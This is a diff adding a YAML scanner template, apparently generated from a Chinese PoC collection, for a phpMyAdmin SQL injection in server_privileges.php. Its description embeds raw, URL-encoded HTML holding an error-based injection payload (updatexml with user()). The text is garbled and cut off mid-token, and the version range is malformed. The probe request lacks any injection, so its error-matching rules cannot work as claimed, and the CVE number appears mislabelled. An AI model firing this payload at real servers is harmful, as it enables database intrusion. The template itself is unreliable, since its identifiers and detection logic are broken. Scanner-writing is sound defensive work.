@@ -1,0 +1,80 @@
+Id:
+VulnIde: 'vuln-Tss-3993'
+Name: 'phpMyadmin SQL注入（CVE-2020-0554）'
+CVEId: 'CVE-2020-0554'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/phpMyAdmin4.8.5/server_privileges.php?ajax_request=true&validate_username=true&username=111'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】phpMyadmin SQL注入（CVE-2020-0554）
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cp data-lake-id="a20d224c568e48b9d67847a2c66a8c01_p_0"%3E影响范围%3C/p%3E%3Cp data-lake-id="9d13b738adcf9dab43a3f9aae26bf70b"%3E%3Cspan class="lake-fontsize-11" style="color: #262626;"%3E 4<4.9.4 and 5>5.0.1%3C/span%3E%3C/p%3E%3Cp data-lake-id="2d786d1029eb2bf6d279c858eae47ead"%3E%3Cspan class="lake-fontsize-11" style="color: #262626;"%3E这里我使用的phpstudy自带的%3C/span%3EphpMyadmin4.8.5%3C/p%3E%3Cp data-lake-id="765437947141d5c7f3f92043c591c52b"%3E首先需要登陆系统%3C/p%3E%3Cp data-lake-id="2119b14a889b13c986cd895638364ef3"%3E口令随意%3C/p%3E%3Cp data-lake-id="f5d7836f10b4442d0b93ee03cbc05ef9"%3E然后是poc%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1/phpMyAdmin4.8.5/server_privileges.php?ajax_request=true&validate_username=true&username=111' and(select%20updatexml(1,concat(0x7e,(SELECT%20user()),0x7e),1))%20--%20%3C/pre%3E%3Cp data-lake-id="23d5eca5740e0bca5e3362f81d0a8e59"%3E这里我使用的mysql监控工具，查看sql语句的拼接情况，比较直观%3C/p%3E%3Cp data-lake-id="8663ca5b0ea48f1987dd1104c4fd5e86"%3E拼接%3C/p%3E%3Cp data-lake-id="4796bf1a47320de0a1ea13c161505491"%3
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-2157）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102157
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: phpMyadmin SQL注入（CVE-2020-0554）
+    Description: |
+      【语料描述】phpMyadmin SQL注入（CVE-2020-0554）
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cp data-lake-id="a20d224c568e48b9d67847a2c66a8c01_p_0"%3E影响范围%3C/p%3E%3Cp data-lake-id="9d13b738adcf9dab43a3f9aae26bf70b"%3E%3Cspan class="lake-fontsize-11" style="color: #262626;"%3E 4<4.9.4 and 5>5.0.1%3C/span%3E%3C/p%3E%3Cp data-lake-id="2d786d1029eb2bf6d279c858eae47ead"%3E%3Cspan class="lake-fontsize-11" style="color: #262626;"%3E这里我使用的phpstudy自带的%3C/span%3EphpMyadmin4.8.5%3C/p%3E%3Cp data-lake-id="765437947141d5c7f3f92043c591c52b"%3E首先需要登陆系统%3C/p%3E%3Cp data-lake-id="2119b14a889b13c986cd895638364ef3"%3E口令随意%3C/p%3E%3Cp data-lake-id="f5d7836f10b4442d0b93ee03cbc05ef9"%3E然后是poc%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://127.0.0.1/phpMyAdmin4.8.5/server_privileges.php?ajax_request=true&validate_username=true&username=111' and(select%20updatexml(1,concat(0x7e,(SELECT%20user()),0x7e),1))%20--%20%3C/pre%3E%3Cp data-lake-id="23d5eca5740e0bca5e3362f81d0a8e59"%3E这里我使用的mysql监控工具，查看sql语句的拼接情况，比较直观%3C/p%3E%3Cp data-lake-id="8663ca5b0ea48f1987dd1104c4fd5e86"%3E拼接%3C/p%3E%3Cp data-lake-id="4796bf1a47320de0a1ea13c161505491"%3
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-2157）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-2157)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-2157). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
